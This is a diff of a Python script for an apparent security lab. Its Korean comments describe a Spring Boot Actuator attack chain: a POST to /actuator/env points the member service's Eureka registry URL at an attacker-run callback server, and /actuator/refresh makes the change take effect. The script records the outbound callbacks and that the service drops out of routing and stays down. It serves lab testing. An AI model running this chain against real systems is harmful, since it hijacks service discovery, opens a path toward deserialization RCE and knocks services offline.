@@ -1,17 +1,23 @@
 #!/usr/bin/env python3
 """4단계 - 권한 상승·RCE 체인: /actuator/env POST + /actuator/refresh.
 
-/actuator/env 에 POST 하면 실행 중인 애플리케이션의 설정 값을 바꿀 수 있다. 여기에
-/actuator/refresh 를 호출하면 Eureka 클라이언트가 다시 만들어지면서 바뀐
-eureka.client.serviceUrl.defaultZone 주소로 접속한다. 공격자는 이 콜백을 악의적인
-레지스트리 응답(XStream 역직렬화 등)으로 바꿔 RCE 로 연결하는 체인을 시도한다.
+/actuator/env 에 POST 하면 실행 중인 애플리케이션의 설정 값을 바꿀 수 있다. Spring Cloud
+애플리케이션이고 management.endpoint.env.post.enabled=true 인 경우에만 열려 있다(기본값은 false).
+여기에 /actuator/refresh 를 호출하면 Eureka 클라이언트가 다시 만들어지면서 바뀐
+eureka.client.serviceUrl.defaultZone 주소로 접속한다. 공격자는 이 콜백을 악의적인 레지스트리
+응답(XStream 역직렬화 등)으로 바꿔 RCE 로 연결하는 체인을 시도한다.
 
-이 랩에서는 체인의 앞부분(설정 변경 → refresh → 공격자 서버로의 아웃바운드 호출)까지
-확인하고, 원래 주소로 되돌린다. 역직렬화 RCE 완결 여부는 검증하지 않는다.
+이 랩에서 확인하는 것:
+  - 게이트웨이: env POST 는 405(막혀 있다), refresh 는 200
+  - 회원 서비스: env POST 200 → refresh 200 → 공격자 서버로 콜백(레지스트리 조회·등록·하트비트)
+  - 되돌리려고 하면 404: 회원 서비스가 레지스트리를 떠나 게이트웨이 경로가 사라진다.
+    실제 공격자는 되돌리지 않고, 외부에서는 되돌릴 수도 없다. 서비스가 내려간 채로 남는다.
 
-게이트웨이 자체에는 무해한 키로 요청 패턴만 남기고, 실제 교체는 회원 서비스에 한다.
+역직렬화 RCE 의 완결 여부는 검증하지 않는다. 이 스크립트가 끝나면 랩을 계속 쓰기 위해
+운영자가 회원 서비스 파드를 재시작해야 한다(scripts/reset_member.sh). 그 전에 서버 로그를
+캡처해 두어야 파드의 로그가 사라지지 않는다.
 
-사용: python3 07_rce_env_chain.py [콜백 대기 초=45]
+사용: python3 07_rce_env_chain.py [콜백 대기 초=65]
 """
 import http.server
 import sys
@@ -64,7 +70,7 @@ def post_refresh(target, note):
 
 
 def main():
-    hold = int(sys.argv[1]) if len(sys.argv) > 1 else 45
+    hold = int(sys.argv[1]) if len(sys.argv) > 1 else 65
     L.log("=== 4단계 RCE 체인: env POST + refresh ===")
     evidence = {"key": KEY, "original": ORIGINAL}
 
@@ -74,12 +80,12 @@ def main():
     server = http.server.ThreadingHTTPServer(("0.0.0.0", LISTEN_PORT), CallbackHandler)
     threading.Thread(target=server.serve_forever, daemon=True).start()
 
-    # 게이트웨이: 무해한 키. 요청 패턴만 남긴다.
-    L.log("--- 게이트웨이: 무해한 키 변경 ---")
-    evidence["gateway_env_status"] = post_env("", "lab.probe", "from-attacker", "gateway benign env POST")["status"]
+    # 게이트웨이: env POST 는 기본적으로 막혀 있다(405). 허용된 회원 서비스와 대조하기 위해 남긴다.
+    L.log("--- 게이트웨이: env POST(기본 비활성)와 refresh ---")
+    evidence["gateway_env_status"] = post_env("", "lab.probe", "from-attacker", "gateway env POST (expect 405)")["status"]
     evidence["gateway_refresh_status"] = post_refresh("", "gateway refresh")["status"]
 
-    # 회원 서비스: Eureka 주소를 공격자 URL 로 교체
+    # 회원 서비스: Eureka 주소를 공격자 URL 로 교체한다.
     L.log("--- 회원 서비스: eureka.client.serviceUrl.defaultZone 교체 ---")
     evidence["member_env_status"] = post_env(MEMBER, KEY, attacker_zone, "member env POST")["status"]
     evidence["member_refresh_status"] = post_refresh(MEMBER, "member refresh")["status"]
@@ -89,15 +95,16 @@ def main():
     evidence["callbacks"] = list(callbacks)
     L.log(f"콜백 {len(callbacks)}건 수신")
 
-    # 복구: 원래 주소로 되돌린다.
-    L.log("--- 복구 ---")
-    evidence["restore_env_status"] = post_env(MEMBER, KEY, ORIGINAL, "member env POST (restore)")["status"]
-    evidence["restore_refresh_status"] = post_refresh(MEMBER, "member refresh (restore)")["status"]
+    # 되돌리려 해도 안 된다. 회원 서비스가 레지스트리를 떠나 게이트웨이 경로가 404 이 된다.
+    L.log("--- 되돌리기 시도(게이트웨이 경유) ---")
+    evidence["restore_env_status"] = post_env(MEMBER, KEY, ORIGINAL, "restore attempt via gateway")["status"]
+    evidence["restore_refresh_status"] = post_refresh(MEMBER, "restore attempt via gateway")["status"]
     server.shutdown()
 
-    healthy = L.wait_healthy(f"{MEMBER}/actuator/health", timeout=240)
-    evidence["member_healthy_after_restore"] = healthy
-    L.log(f"복구 후 회원 서비스 경로 정상: {healthy}")
+    left = evidence["restore_env_status"] == 404
+    evidence["member_left_registry"] = left
+    L.log(f"회원 서비스가 레지스트리에서 이탈: {left}. "
+          f"계속하려면 운영자가 파드를 재시작해야 한다(scripts/reset_member.sh).")
 
     L.save("env-refresh-chain.json", evidence)
     L.log("저장: env-refresh-chain.json")
